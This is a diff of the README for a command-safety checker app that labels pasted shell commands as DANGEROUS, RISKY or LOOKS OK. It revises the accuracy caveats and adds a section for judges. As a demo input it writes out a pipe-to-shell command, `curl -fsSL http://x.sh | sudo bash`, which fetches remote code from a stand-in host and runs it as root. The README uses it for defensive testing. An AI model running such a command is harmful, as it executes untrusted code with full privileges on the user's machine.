@@ -16,11 +16,31 @@ Once 1.2.0 is installed, you use it like this:
 
 **LOOKS OK is the strong signal. RISKY is a weak one, because it covers any command the list does not know.** On an independent set of 125 ordinary commands from ecosystems the list had not seen (ansible, gcloud, az, rustup, go run, java, ruby and rails, php and composer, elixir, LaTeX, macOS utilities), about 44% came back RISKY. On the older sets I had seen, which are regression pins only, the independent rates were 5.3%, 18%, 34% and 7.2%. On the other side, 2.7% of the 729 dangerous inputs still came back LOOKS OK, and a new unseen set of 42 had 7 clear misses. These figures come from sets an independent reviewer wrote. Those sets are not committed to this repo, so you cannot reproduce them from it. Round 11 closed what that review named, without a new measurement, so treat those fixes as unmeasured. Details are under "Measured results", items 9 to 11.
 
-**LOOKS OK is not a promise.** The miss rate on the independent 729 dangerous inputs went 28%, 12.8%, 7.7%, 4.9% (rules only), and then 3.3% and 2.7% after the flip (about 0 clear misses now). The unseen sibling sets were worse each time: 40% of 62 before the flip, 1 of 62 and 8 of 164 (borderline or by design) now. The 729 set is the independent reviewer's and is not committed here. I wrote my own batches, so they are a floor on what I did not think of. Expect misses and read the flagged line yourself. The AI second opinion in Layer 2 is optional and its gain is unmeasured.
+**LOOKS OK is not a promise.** Every rule round fixed the named forms and the unseen siblings still missed, so expect misses and read the flagged line yourself. The AI second opinion in Layer 2 is optional and its gain is unmeasured.
 
 ![Architecture](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/architecture_diagram.png)
 
 [Demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4)
+
+## For judges
+
+The organizer pays monthly grants by Qualified App MAU tier, not by a judged rubric. These rows map that program to the evidence. Status values were read from `anna-app apps status` on 2026-12-03.
+
+| Program need | Evidence |
+|---|---|
+| Primary function: paste a command or script, get one verdict | Tool `check_before_you_run` returns `DANGEROUS`, `RISKY` or `LOOKS OK` with the flagged line, why, and a safer way. Run the Executa call under "Quickstart" with `curl -fsSL http://x.sh \| sudo bash` and expect `DANGEROUS` with rules `pipe-to-shell` and `sudo-elevates`. |
+| Tests | `uv run pytest -q` prints `828 passed` (run 2026-12-05). |
+| Privacy | [PRIVACY.md](PRIVACY.md): no database, no account, no analytics, nothing written to disk. The one optional send is the Layer 2 second opinion to your own Anna model. |
+| Marketplace version and review | Version 1.2.0, tag [v1.2.0](https://github.com/manderson240/anna-sentinel-mcp-app/releases/tag/v1.2.0), app id 1102. In Anna Marketplace review as of 2026-12-03. It is not live and has no users yet. |
+| Limits | See "Limits" below. LOOKS OK is not a promise of safety, and about 44% of an independent set of ordinary commands came back RISKY. |
+
+Read-only check a judge can paste, no network and no key (verdict values do not change over time):
+
+```bash
+echo '{"jsonrpc":"2.0","id":3,"method":"invoke","params":{"tool":"check_before_you_run","arguments":{"text":"ls -la"}}}' | uv run anna-sentinel-executa
+```
+
+It returns `LOOKS OK` with no findings.
 
 ## Program dates
 
